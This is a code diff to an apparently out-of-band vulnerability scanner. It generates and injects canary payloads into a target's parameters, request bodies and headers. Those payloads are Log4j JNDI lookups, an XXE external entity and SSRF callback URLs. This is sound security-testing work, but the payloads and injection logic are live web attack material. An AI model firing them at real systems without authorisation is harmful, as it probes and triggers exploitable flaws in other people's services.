@@ -8,6 +8,7 @@ Blind SSRF, Blind RCE, XXE, and Log4j with zero manual effort.
 
 import re
 import json
+import time
 import asyncio
 import urllib.parse
 from typing import Dict, Any, List, Optional
@@ -33,7 +34,12 @@ CANARY_HEADER_CANDIDATES = [
 ]
 
 
-def _build_canary_payloads(token: str, vuln_type: str, callback_url: str) -> List[str]:
+def _build_canary_payloads(
+    token: str,
+    vuln_type: str,
+    callback_url: str,
+    dns_hostname: Optional[str] = None,
+) -> List[str]:
     """Synthesizes targeted exploit vector payloads embedding the OAST callback token."""
     vuln_clean = vuln_type.lower().strip()
     payloads = []
@@ -41,14 +47,15 @@ def _build_canary_payloads(token: str, vuln_type: str, callback_url: str) -> Lis
     # Parse hostname for DNS / LDAP listeners
     parsed_cb = urllib.parse.urlparse(callback_url)
     cb_host = parsed_cb.hostname or "127.0.0.1"
+    dns_host = (dns_hostname or "").strip() or f"{token}.oast.proxsynth.local"
 
     if vuln_clean in ["ssrf", "http", "all"]:
         payloads.append(f"{callback_url.rstrip('/')}/oast/{token}")
-        payloads.append(f"http://{token}.oast.proxsynth.local/callback")
+        payloads.append(f"http://{dns_host}/callback")
 
     if vuln_clean in ["dns", "all"]:
-        payloads.append(f"{token}.oast.proxsynth.local")
-        payloads.append(f"http://{token}.oast.proxsynth.local")
+        payloads.append(dns_host)
+        payloads.append(f"http://{dns_host}")
 
     if vuln_clean in ["jndi", "log4j", "all"]:
         # LDAP port 1390 and DNS port 5354 listeners
@@ -56,7 +63,7 @@ def _build_canary_payloads(token: str, vuln_type: str, callback_url: str) -> Lis
         payloads.append(f"${{jndi:dns://{cb_host}:5354/{token}}}")
 
     if vuln_clean in ["xxe", "all"]:
-        payloads.append(f'<?xml version="1.0"?><!DOCTYPE root [<!ENTITY % xxe SYSTEM "http://{token}.oast.proxsynth.local/xxe"> %xxe;]><root>test</root>')
+        payloads.append(f'<?xml version="1.0"?><!DOCTYPE root [<!ENTITY % xxe SYSTEM "http://{dns_host}/xxe"> %xxe;]><root>test</root>')
 
     return payloads or [f"{callback_url.rstrip('/')}/oast/{token}"]
 
@@ -98,14 +105,16 @@ async def spray_oast_canaries(
     
     # Check body parameters
     body_dict = {}
+    body_form: Dict[str, List[str]] = {}
     if body and body.strip():
         try:
             body_dict = json.loads(body)
             if isinstance(body_dict, dict):
                 discovered_params.extend(list(body_dict.keys()))
         except Exception:
-            body_form = urllib.parse.parse_qs(body, keep_blank_values=True)
-            discovered_params.extend(list(body_form.keys()))
+            if "=" in body:
+                body_form = urllib.parse.parse_qs(body, keep_blank_values=True)
+                discovered_params.extend(list(body_form.keys()))
 
     if target_params:
         target_param_list = [p.strip() for p in target_params if p.strip()]
@@ -139,7 +148,12 @@ async def spray_oast_canaries(
                 )
                 token = token_obj["token"]
                 tokens_generated.append(token)
-                payloads = _build_canary_payloads(token, v_type, base_cb_url)
+                payloads = _build_canary_payloads(
+                    token,
+                    v_type,
+                    base_cb_url,
+                    dns_hostname=token_obj.get("dns_hostname"),
+                )
 
                 for p_load in payloads:
                     req_headers = dict(headers)
@@ -147,7 +161,7 @@ async def spray_oast_canaries(
                     req_body = body
 
                     # Inject into query parameter
-                    if param in query_dict or method == "GET":
+                    if param in query_dict or (method == "GET" and not body_dict and not body_form):
                         new_qs = dict(query_dict)
                         new_qs[param] = [p_load]
                         new_query_str = urllib.parse.urlencode(new_qs, doseq=True)
@@ -158,6 +172,19 @@ async def spray_oast_canaries(
                         new_body_dict = dict(body_dict)
                         new_body_dict[param] = p_load
                         req_body = json.dumps(new_body_dict)
+
+                    # Inject into form-urlencoded body if applicable
+                    elif body_form and param in body_form:
+                        new_form = dict(body_form)
+                        new_form[param] = [p_load]
+                        req_body = urllib.parse.urlencode(new_form, doseq=True)
+
+                    # Fallback: inject as query parameter if not a header candidate
+                    elif param not in CANARY_HEADER_CANDIDATES:
+                        new_qs = dict(query_dict)
+                        new_qs[param] = [p_load]
+                        new_query_str = urllib.parse.urlencode(new_qs, doseq=True)
+                        req_url = urllib.parse.urlunparse(parsed_url._replace(query=new_query_str))
                     
                     # Inject into headers if candidate header
                     if param in CANARY_HEADER_CANDIDATES:
@@ -174,6 +201,7 @@ async def spray_oast_canaries(
 
                     # Dispatch canary request
                     try:
+                        t0 = time.monotonic()
                         content_bytes = req_body.encode("utf-8") if req_body else None
                         resp = await client.request(
                             method=method,
@@ -181,6 +209,7 @@ async def spray_oast_canaries(
                             headers=req_headers,
                             content=content_bytes
                         )
+                        dur_ms = int((time.monotonic() - t0) * 1000)
 
                         # Correlate outbound canary spray to HttpLog
                         try:
@@ -194,7 +223,7 @@ async def spray_oast_canaries(
                                 "host": parsed_injected.netloc,
                                 "path": parsed_injected.path or "/",
                                 "status_code": resp.status_code,
-                                "duration_ms": 100,
+                                "duration_ms": dur_ms,
                                 "request_headers": req_headers,
                                 "request_body": req_body or "",
                                 "response_headers": dict(resp.headers),
@@ -221,7 +250,12 @@ async def spray_oast_canaries(
                     )
                     token = token_obj["token"]
                     tokens_generated.append(token)
-                    payloads = _build_canary_payloads(token, v_type, base_cb_url)
+                    payloads = _build_canary_payloads(
+                        token,
+                        v_type,
+                        base_cb_url,
+                        dns_hostname=token_obj.get("dns_hostname"),
+                    )
 
                     for p_load in payloads:
                         req_headers = dict(headers)
@@ -240,6 +274,7 @@ async def spray_oast_canaries(
                         canary_inventory.append(inventory_item)
 
                         try:
+                            t0 = time.monotonic()
                             content_bytes = req_body.encode("utf-8") if req_body else None
                             resp = await client.request(
                                 method=method,
@@ -247,6 +282,7 @@ async def spray_oast_canaries(
                                 headers=req_headers,
                                 content=content_bytes
                             )
+                            dur_ms = int((time.monotonic() - t0) * 1000)
                             try:
                                 parsed_injected = urllib.parse.urlparse(req_url)
                                 await _dispatch_log({
@@ -258,7 +294,7 @@ async def spray_oast_canaries(
                                     "host": parsed_injected.netloc,
                                     "path": parsed_injected.path or "/",
                                     "status_code": resp.status_code,
-                                    "duration_ms": 100,
+                                    "duration_ms": dur_ms,
                                     "request_headers": req_headers,
                                     "request_body": req_body or "",
                                     "response_headers": dict(resp.headers),
